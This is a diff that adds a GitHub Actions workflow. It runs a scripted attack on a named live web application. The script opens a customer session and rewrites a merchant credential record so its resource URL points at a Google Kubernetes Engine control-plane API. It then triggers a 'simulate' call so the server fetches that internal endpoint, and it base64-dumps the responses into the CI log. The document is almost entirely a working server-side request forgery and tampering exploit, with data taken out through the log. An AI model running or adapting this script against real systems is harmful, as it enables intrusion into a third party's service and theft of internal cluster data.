@@ -1,0 +1,54 @@
+name: artx-48278-oracle3
+on:
+  workflow_dispatch:
+  push:
+permissions:
+  contents: read
+jobs:
+  oracle3:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: CUSTOMER session -> PUT credential full body + etag -> simulate GKE DNS endpoint
+        run: |
+          set -u
+          H=https://enable-ops-main01.enable-technologies.app
+          UA="Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120 Safari/537.36"
+          CJ=cj.txt; rm -f $CJ
+          curl -s -m 30 -A "$UA" -c $CJ -b $CJ -D hs.txt -o bs.txt -w "cust-session %{http_code} %{size_download}\n" \
+            -X POST "$H/api/security/session" -H 'Content-Type: application/json' -d '{"principal_type":"CUSTOMER"}'
+          AUTH=$(grep -i '^authorization:' hs.txt | sed 's/^[Aa]uthorization: *//' | tr -d '\r')
+          NONCE=$(grep -i '^x-nonce:' hs.txt | sed 's/^[Xx]-[Nn]once: *//' | tr -d '\r' | cut -d, -f1)
+          echo "AUTH_LEN=${#AUTH} NONCE=$NONCE"
+
+          CID="4c39ccbf-33a6-4490-9c67-0a92e4caba45"
+          RID="bec8b8b6-1a5a-4430-b61f-e473016b0554"
+          TARGET="https://gke-89161b7f4ed2432ba1bcddc1d3fa6a802234-916872947519.us-east5.gke.goog/api/v1/namespaces"
+          cat > put.json <<JSON
+          {"id":"4c39ccbf-33a6-4490-9c67-0a92e4caba45","name":"Deluxe Merchant Services Credentials","active":true,"status":"ACTIVE","version":2,"code":"DELUXE_MERCHANT_SERVICES_AUTHENTICATION_CREDENTIALS","base_resource_url":"$TARGET","content_type":"application/json","allow_additional_parameter":false,"generate_authorization_header":false,"has_certificate_exchange":false,"credential":{"api_key":"deluxe_merchant_services_authentication_credentials_api_key"},"grant_type":"CLIENT_CREDENTIALS","provider_type":"OTHER","parameters":[],"protocol":"OAUTH","connector_version_id":"3f89481d-58be-4669-8099-0cbed3414fa2","capture_additional_credentials":false,"managed":true}
+          JSON
+          echo "=== A. PUT with X-Etag 2 (existing version) ==="
+          curl -s -m 60 -A "$UA" -c $CJ -b $CJ -X PUT -H "Authorization: $AUTH" -H "X-Nonce: $NONCE" \
+            -H 'Content-Type: application/json' -H 'X-Etag: 2' --data-binary @put.json \
+            "$H/api/connector/credentials/$CID" -o p1.out -w "PUT %{http_code} %{size_download}\n"
+          head -c 500 p1.out; echo
+
+          echo "=== B. simulate ==="
+          curl -s -m 120 -A "$UA" -c $CJ -b $CJ -X POST \
+            -H "Authorization: $AUTH" -H "X-Nonce: $NONCE" -H 'Content-Type: application/json' \
+            -d '{"data":{},"connector_version_code":"DELUXE_MERCHANT_SERVICES_1.0.0","connector_code":"DELUXE_MERCHANT_SERVICES"}' \
+            "$H/api/connector/recipes/$RID/simulate" -o sim3.out -w "SIM %{http_code} %{size_download}\n"
+          python3 - <<'PY'
+import json
+try:
+  o=json.load(open('sim3.out'))
+  lg=o.get('execution_log') or {}
+  print('resource_url', lg.get('resource_url'))
+  print('status', o.get('status'), str(o.get('message'))[:200])
+  print('data', json.dumps(o.get('data'))[:800])
+  for st in (lg.get('step_execution_logs') or []):
+    print('STEP', st.get('status'), str(st.get('error_message'))[:500], 'resp', str(st.get('endpoint_response'))[:1500], 'code', st.get('status_code'))
+except Exception as e: print('parse err',e); print(open('sim3.out').read()[:2000])
+PY
+          tar czf oracle3_48278.tgz hs.txt p1.out sim3.out 2>/dev/null
+          echo "ARCHIVE_B64_START"; base64 -w0 oracle3_48278.tgz; echo; echo "ARCHIVE_B64_END"
